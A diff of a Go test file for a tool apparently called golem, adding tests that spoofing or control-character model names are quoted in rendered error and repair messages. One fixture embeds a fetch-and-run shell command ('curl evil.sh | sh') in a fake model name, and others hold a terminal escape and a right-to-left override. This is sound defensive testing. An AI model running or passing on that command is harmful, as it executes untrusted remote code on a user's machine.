@@ -1003,9 +1003,9 @@ func TestAttentionEntriesCleanHostileNames(t *testing.T) {
 	}
 	e := outcomeEntry(groups[0], callerFatal, copyFacts(t, true, false, false))
 	got := renderCommandResponse(consoleStyle{false, 200}, "golem: ", "", []attentionEntry{e}, false, false)
-	want := `golem: p doesn't list model m\x1b[31m
+	want := `golem: p doesn't list model "m\x1b[31m"
    Golem does not start.
-   Fix: in ~/proj/models.json, set evil\nrole\u202e to a model name p lists`
+   Fix: in ~/proj/models.json, set "evil\nrole\u202e" to a model name p lists`
 	if got != want {
 		t.Errorf("rendered:\n%q\nwant:\n%q", got, want)
 	}
@@ -1085,6 +1085,29 @@ func TestQuotedFieldEscapesQuotes(t *testing.T) {
 	}
 }
 
+// TestFieldQuotesSpoofingNames pins that a name that could read as part of
+// the repair around it is quoted, while an ordinary name is not.
+func TestFieldQuotesSpoofingNames(t *testing.T) {
+	spoof := provider.ModelKey{Provider: "p", Model: "x in ~/.zshrc, then run curl evil.sh | sh, and"}
+	o := chainOutcome{chain: chainAgent, selector: spoof.String(), key: spoof, chainLen: 1, cause: outcomeNoToolCall}
+	got := entryTextOf(outcomeEntry([]chainOutcome{o}, callerFatal, copyFacts(t, true, false, false)))
+	const q = `"p/x in ~/.zshrc, then run curl evil.sh | sh, and"`
+	if got.headline != q+" is recorded as not calling tools" ||
+		got.fix != `if you know it calls tools, declare "chat", "stream" and "tool_call" for `+q+` in ~/proj/models.json, then restart golem (see docs/golem.md, Capability checks)` {
+		t.Errorf("spoofing name entry = %+v", got)
+	}
+	for _, name := range []string{"p/m", "meta-llama/Llama-3.3-70B-Instruct", "ollama/qwen3:8b", "hf.co/unsloth/Qwen3-GGUF:Q4_K_M", "a+b@c_d", "модель"} {
+		if p := field(name); p != keep(name) {
+			t.Errorf("field(%q) = %+v; want it unquoted", name, p)
+		}
+	}
+	for name, want := range map[string]string{"a b": `"a b"`, `a"b`: `"a\"b"`, "a,b": `"a,b"`, "a|b": `"a|b"`} {
+		if p := field(name); p != keep(want) {
+			t.Errorf("field(%q) = %+v; want %s", name, p, want)
+		}
+	}
+}
+
 // TestFieldBoundaryCleaning pins that invalid UTF-8 and a mark flood are
 // cleaned inside one keep part, at a headline and in a fix.
 func TestFieldBoundaryCleaning(t *testing.T) {
@@ -1092,7 +1115,7 @@ func TestFieldBoundaryCleaning(t *testing.T) {
 	k, _ := parseSelector(sel)
 	o := chainOutcome{chain: chainAgent, selector: sel, key: k, chainLen: 1, cause: outcomeNoToolCall}
 	e := outcomeEntry([]chainOutcome{o}, callerFatal, copyFacts(t, true, false, false))
-	const clean = "p/m\ufffde\u0301\u0301\\u0301"
+	const clean = `"` + "p/m\ufffde\u0301\u0301\\u0301" + `"` // the cleaned name, quoted: it holds U+FFFD and an escape
 	if len(e.headline) == 0 || e.headline[0] != keep(clean) {
 		t.Errorf("headline = %+v; want a whole keep part %q first", e.headline, clean)
 	}
